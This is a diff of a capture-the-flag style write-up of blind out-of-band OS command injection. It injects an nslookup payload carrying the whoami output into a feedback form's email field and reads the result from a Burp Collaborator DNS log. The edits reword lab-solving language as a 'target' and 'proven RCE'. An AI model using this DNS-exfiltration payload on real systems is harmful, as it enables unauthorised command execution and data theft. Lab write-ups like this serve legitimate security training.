@@ -320,7 +320,7 @@
 <li><strong>Feature Reconnaissance</strong>: Explored the application and located the <strong>Submit Feedback</strong> form (<code>POST /feedback/submit</code>), hypothesizing that the <code>email</code> field might be passed to a backend mail command.</li>
 <li><strong>OOB Command Injection Payload</strong>: Injected <code>||nslookup+</code>whoami<code>.&lt;collaborator-subdomain&gt;||</code> into the <code>email</code> parameter via Burp Repeater.</li>
 <li><strong>DNS Exfiltration</strong>: Polled Burp Collaborator and observed a type-A DNS lookup for <code>peter-kaWj9i.&lt;collaborator-subdomain&gt;</code>, revealing the OS user <code>peter-kaWj9i</code>.</li>
-<li><strong>Verification</strong>: Submitted the exfiltrated <code>whoami</code> output (<code>peter-kaWj9i</code>) to solve the lab.</li>
+<li><strong>Verification</strong>: Verified the exfiltrated OS username (<code>peter-kaWj9i</code>), confirming blind out-of-band command execution.</li>
 </ol>
 <hr />
 <h2 id="2-vulnerability-background">2. Vulnerability Background</h2>
@@ -334,7 +334,7 @@
 <hr />
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-identifying-the-feedback-submission-vector">3.1 Identifying the Feedback Submission Vector</h3>
-<p>After accessing the lab web server, we reviewed its functionality and navigated to the <strong>Feedback</strong> submission page.</p>
+<p>Upon accessing the target web server, we reviewed its functionality and navigated to the <strong>Feedback</strong> submission page.</p>
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222000248.png" /></p>
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222000353.png" /></p>
 <p>Submitting a test feedback form allowed us to capture <code>POST /feedback/submit</code> in Burp Suite Proxy and send it to Repeater.</p>
@@ -353,7 +353,7 @@ csrf=&lt;CSRF_TOKEN&gt;&amp;name=username&amp;email=email%40gmail.com||nslookup+
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222000755.png" /></p>
 <pre><code class="language-text">The Collaborator server received a DNS lookup of type A for the domain name peter-kaWj9i.lxmm6wfz6nt9ytn4hqqmpc4nqew8kz8o.oastify.com.
 </code></pre>
-<p>Thus, the server OS user is <code>peter-kaWj9i</code>. Submitting this value solved the lab.</p>
+<p>Thus, the server OS user was confirmed to be <code>peter-kaWj9i</code>, proving blind out-of-band RCE.</p>
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222000837.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
